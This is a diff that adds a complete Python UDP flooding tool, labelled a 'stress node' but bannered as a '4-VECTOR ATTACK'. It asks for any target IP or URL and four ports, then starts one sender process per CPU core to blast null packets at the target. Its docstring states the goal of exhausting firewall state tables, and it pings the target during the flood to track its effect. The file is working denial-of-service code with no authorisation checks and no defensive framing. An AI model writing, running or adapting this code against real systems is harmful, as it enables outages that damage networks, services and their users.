@@ -1,0 +1,122 @@
+import socket
+import multiprocessing
+import time
+import os
+import platform
+import subprocess
+import sys
+
+# =============================================================================
+# ULTIMATE VELOCITY PARAMETERS
+# =============================================================================
+PACKET_SIZE = 64
+CORE_COUNT = max(1, multiprocessing.cpu_count() - 1)
+BUFFER_SIZE = 2**22
+
+class GlobalStats:
+    def __init__(self):
+        self.packets_sent = multiprocessing.Value('l', 0)
+        self.is_running = multiprocessing.Value('b', True)
+        self.peak_pps = multiprocessing.Value('i', 0)
+
+# =============================================================================
+# THE MULTI-PORT ENGINE
+# =============================================================================
+def multi_port_engine(ip, port_list, duration, stats):
+    """
+    Rotates through 4 specific ports to force firewall state-table exhaustion.
+    """
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    sock.setblocking(False)
+    
+    try:
+        sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, BUFFER_SIZE)
+    except:
+        pass
+
+    payload = b"\x00" * PACKET_SIZE
+    fire = sock.sendto
+    stop_at = time.time() + duration
+
+    while time.time() < stop_at and stats.is_running.value:
+        try:
+            # Hit each of the 4 ports in a rapid burst
+            for port in port_list:
+                # Unrolling: Send 100 packets to each port per iteration
+                target = (ip, port)
+                for _ in range(100):
+                    fire(payload, target)
+                
+                with stats.packets_sent.get_lock():
+                    stats.packets_sent.value += 100
+        except (BlockingIOError, socket.error):
+            continue
+    sock.close()
+
+# =============================================================================
+# MONITOR & MAIN INTERFACE
+# =============================================================================
+def get_ping_status(ip):
+    flag = "-n" if platform.system().lower() == "windows" else "-c"
+    try:
+        cmd = ["ping", flag, "1", ip]
+        out = subprocess.check_output(cmd, stderr=subprocess.STDOUT, universal_newlines=True, timeout=1)
+        return out.split("time=")[1].split("ms")[0].strip() + "ms" if "time=" in out else "TIMEOUT"
+    except:
+        return "FILTERED"
+
+def main():
+    while True:
+        os.system('cls' if os.name == 'nt' else 'clear')
+        print("==========================================================")
+        print("   MULTI-PORT STRESS NODE v12.0 (4-VECTOR ATTACK)         ")
+        print("==========================================================")
+        
+        target_raw = input("[+] Target URL/IP: ")
+        if target_raw.lower() == 'exit': break
+
+        try:
+            target_ip = socket.gethostbyname(target_raw.replace("http://","").replace("https://","").split('/')[0])
+            
+            # Input 4 ports separated by commas (e.g., 80,443,22,53)
+            port_input = input("[+] Enter 4 Ports (e.g. 80,443,53,22): ")
+            port_list = [int(p.strip()) for p in port_input.split(',')]
+            
+            if len(port_list) != 4:
+                print("[!] Please enter exactly 4 ports."); time.sleep(2); continue
+                
+            duration = int(input("[+] Duration (Secs): "))
+        except:
+            print("[!] Input Error."); time.sleep(2); continue
+
+        stats = GlobalStats()
+        processes = []
+        
+        print(f"\n[!] INITIATING 4-PORT BURST ON {target_ip}...")
+        
+        for _ in range(CORE_COUNT):
+            p = multiprocessing.Process(target=multi_port_engine, args=(target_ip, port_list, duration, stats))
+            p.daemon = True
+            p.start()
+            processes.append(p)
+
+        start_time = time.time()
+        try:
+            while time.time() - start_time < duration:
+                time.sleep(1)
+                elapsed = time.time() - start_time
+                pps = int(stats.packets_sent.value / elapsed)
+                if pps > stats.peak_pps.value: stats.peak_pps.value = pps
+                
+                ping = get_ping_status(target_ip)
+                print(f" >> [PPS: {pps:,}] | [Ping: {ping}] | [Target: {target_ip}]      ", end='\r')
+        except KeyboardInterrupt:
+            stats.is_running.value = False
+
+        for p in processes: p.terminate()
+        print(f"\n\n--- TEST COMPLETE ---\nPeak PPS: {stats.peak_pps.value:,}\nPorts Targeted: {port_list}")
+        input("\n[Press Enter]")
+
+if __name__ == "__main__":
+    multiprocessing.freeze_support()
+    main()
